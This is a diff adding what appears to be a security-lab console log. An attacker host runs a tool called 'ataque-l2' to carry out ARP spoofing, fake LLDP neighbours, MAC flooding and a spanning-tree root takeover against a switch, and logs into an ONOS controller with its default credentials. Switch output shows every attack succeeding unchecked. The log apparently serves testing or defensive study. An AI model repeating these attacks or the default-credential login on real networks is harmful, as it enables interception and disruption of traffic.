@@ -1,0 +1,224 @@
+[usu-S1]$ curl -s -o /dev/null -m 10 -w '%{http_code} %{time_total}' http://172.20.100.10/
+200 0.080395** WARNING: connection is not using a post-quantum key exchange algorithm.
+
+[atk-L2]$ ip addr add 132.1.2.250/24 dev eth0 2>/dev/null; true
+
+
+[atk-L2]$ curl -s -m 6 -o /dev/null -w '%{http_code}' -u onos:rocks http://132.1.2.1:8181/onos/v1/devices; echo; ping -c2 -W1 132.1.2.1 | tail -2
+200
+2 packets transmitted, 2 received, 0% packet loss, time 1001ms
+rtt min/avg/max/mdev = 3.786/4.876/5.966/1.090 ms
+
+[atk-L2]$ ip addr del 132.1.2.250/24 dev eth0 2>/dev/null; true
+
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show ip arp inspection statistics vlan 10
+
+ Vlan      Forwarded        Dropped     DHCP Drops      ACL Drops
+ ----      ---------        -------     ----------      ---------
+   10              0              0              0              0
+
+ Vlan   DHCP Permits    ACL Permits  Probe Permits   Source MAC Failures
+ ----   ------------    -----------  -------------   -------------------
+   10              0              0              0                     0
+
+ Vlan   Dest MAC Failures   IP Validation Failures   Invalid Protocol Data
+ ----   -----------------   ----------------------   ---------------------
+   10                   0                        0                       0
+Switch#
+
+[atk-L2]$ ataque-l2 arp --segundos 16 > /tmp/a1.log 2>&1
+
+
+[usu-S1]$ ping -c1 -W1 172.20.2.1 >/dev/null; ip neigh show 172.20.2.1
+172.20.2.1 dev eth0 lladdr 02:42:5e:3c:9f:00 REACHABLE
+
+PE-Sur#enable
+PE-Sur#show ip arp 172.20.2.11
+Protocol  Address          Age (min)  Hardware Addr   Type   Interface
+Internet  172.20.2.11             0   0242.5e3c.9f00  ARPA   GigabitEthernet0/0
+PE-Sur#
+
+[atk-L2]$ cat /tmp/a1.log
+[*] arp desde 02:42:5e:3c:9f:00 (2026-12-02T23:13:32)
+{"ataque": "arp", "inicio": "2026-12-02T23:13:32", "tramas": 32, "atacante": "02:42:5e:3c:9f:00", "victima": ["172.20.2.11", "02:42:9f:c8:6c:00"], "gw": ["172.20.2.1", "ca:04:56:ae:00:08"]}
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show ip arp inspection statistics vlan 10
+
+ Vlan      Forwarded        Dropped     DHCP Drops      ACL Drops
+ ----      ---------        -------     ----------      ---------
+   10              0              0              0              0
+
+ Vlan   DHCP Permits    ACL Permits  Probe Permits   Source MAC Failures
+ ----   ------------    -----------  -------------   -------------------
+   10              0              0              0                     0
+
+ Vlan   Dest MAC Failures   IP Validation Failures   Invalid Protocol Data
+ ----   -----------------   ----------------------   ---------------------
+   10                   0                        0                       0
+Switch#show ip arp inspection log
+Total Log Buffer Size : 32
+Syslog rate : 5 entries per 1 seconds.
+Smartlog is not enabled
+
+No entries in log buffer.
+Switch#
+
+[usu-S1]$ ip neigh flush 172.20.2.1
+
+
+PE-Sur#enable
+PE-Sur#clear arp-cache
+PE-Sur#
+
+[atk-L2]$ ataque-l2 lldp --segundos 10 > /tmp/a3.log 2>&1
+
+
+[atk-L2]$ cat /tmp/a3.log
+[*] lldp desde 02:42:5e:3c:9f:00 (2026-12-02T23:14:31)
+
+[atk-L2]$ cat /tmp/a3.log
+[*] lldp desde 02:42:5e:3c:9f:00 (2026-12-02T23:14:31)
+
+[atk-L2]$ cat /tmp/a3.log
+[*] lldp desde 02:42:5e:3c:9f:00 (2026-12-02T23:14:31)
+{"ataque": "lldp", "inicio": "2026-12-02T23:14:31", "tramas": 5, "vecino_falso": "CORE-FALSO / Gi9/9"}
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show lldp neighbors
+Capability codes:
+    (R) Router, (B) Bridge, (T) Telephone, (C) DOCSIS Cable Device
+    (W) WLAN Access Point, (P) Repeater, (S) Station, (O) Other
+
+Device ID           Local Intf     Hold-time  Capability      Port ID
+CORE-FALSO          Gi0/3          120        B,R             Gi9/9
+
+Total entries displayed: 1
+
+Switch#
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show mac address-table count
+
+Mac Entries for Vlan 1:
+---------------------------
+Dynamic Address Count  : 14
+Static  Address Count  : 0
+Total Mac Addresses    : 14
+
+Total Mac Address Space Available: 70152664
+
+Switch#show port-security interface Gi0/3
+Port Security              : Disabled
+Port Status                : Secure-down
+Violation Mode             : Shutdown
+Aging Time                 : 0 mins
+Aging Type                 : Absolute
+SecureStatic Address Aging : Disabled
+Maximum MAC Addresses      : 1
+Total MAC Addresses        : 0
+Configured MAC Addresses   : 0
+Sticky MAC Addresses       : 0
+Last Source Address:Vlan   : 0000.0000.0000:0
+Security Violation Count   : 0
+
+Switch#
+
+[atk-L2]$ ataque-l2 macflood --tramas 3000 > /tmp/a4.log 2>&1
+
+
+[atk-L2]$ cat /tmp/a4.log
+[*] macflood desde 02:42:5e:3c:9f:00 (2026-12-02T23:15:21)
+
+[atk-L2]$ cat /tmp/a4.log
+[*] macflood desde 02:42:5e:3c:9f:00 (2026-12-02T23:15:21)
+{"ataque": "macflood", "inicio": "2026-12-02T23:15:21", "tramas": 3000, "macs_distintas": 3000, "duracion_s": 7.8}
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show mac address-table count
+
+Mac Entries for Vlan 1:
+---------------------------
+Dynamic Address Count  : 3014
+Static  Address Count  : 0
+Total Mac Addresses    : 3014
+
+Total Mac Address Space Available: 70152664
+
+Switch#show port-security interface Gi0/3
+Port Security              : Disabled
+Port Status                : Secure-down
+Violation Mode             : Shutdown
+Aging Time                 : 0 mins
+Aging Type                 : Absolute
+SecureStatic Address Aging : Disabled
+Maximum MAC Addresses      : 1
+Total MAC Addresses        : 0
+Configured MAC Addresses   : 0
+Sticky MAC Addresses       : 0
+Last Source Address:Vlan   : 0000.0000.0000:0
+Security Violation Count   : 0
+
+Switch#
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show spanning-tree vlan 1 | include Root|Address|Priority
+  Root ID    Priority    32769
+             Address     0c03.f7c3.0000
+  Bridge ID  Priority    32769  (priority 32768 sys-id-ext 1)
+             Address     0c03.f7c3.0000
+Switch#
+
+[atk-L2]$ ataque-l2 bpdu --segundos 12 > /tmp/a2.log 2>&1
+
+
+Switch#
+Switch#enable
+Switch#terminal length 0
+Switch#show spanning-tree vlan 1
+
+VLAN0001
+  Spanning tree enabled protocol ieee
+  Root ID    Priority    0
+             Address     0242.5e3c.9f00
+             Cost        4
+             Port        4 (GigabitEthernet0/3)
+             Hello Time   2 sec  Max Age 20 sec  Forward Delay 15 sec
+
+  Bridge ID  Priority    32769  (priority 32768 sys-id-ext 1)
+             Address     0c03.f7c3.0000
+             Hello Time   2 sec  Max Age 20 sec  Forward Delay 15 sec
+             Aging Time  300 sec
+
+Interface           Role Sts Cost      Prio.Nbr Type
+------------------- ---- --- --------- -------- --------------------------------
+Gi0/0               Desg FWD 4         128.1    P2p 
+Gi0/1               Desg FWD 4         128.2    P2p 
+Gi0/2               Desg FWD 4         128.3    P2p 
+Gi0/3               Root FWD 4         128.4    P2p 
+Gi1/0               Desg FWD 4         128.5    P2p 
+Gi1/1               Desg FWD 4         128.6    P2p 
+Gi1/2               Desg FWD 4         128.7    P2p 
+Gi1/3               Desg FWD 4         128.8    P2p 
+
+
+Switch#show interfaces status err-disabled
+Switch#
+
+[atk-L2]$ cat /tmp/a2.log
+[*] bpdu desde 02:42:5e:3c:9f:00 (2026-12-02T23:16:05)
+{"ataque": "bpdu", "inicio": "2026-12-02T23:16:05", "tramas": 6, "root_falso": "0/02:42:5e:3c:9f:00"}
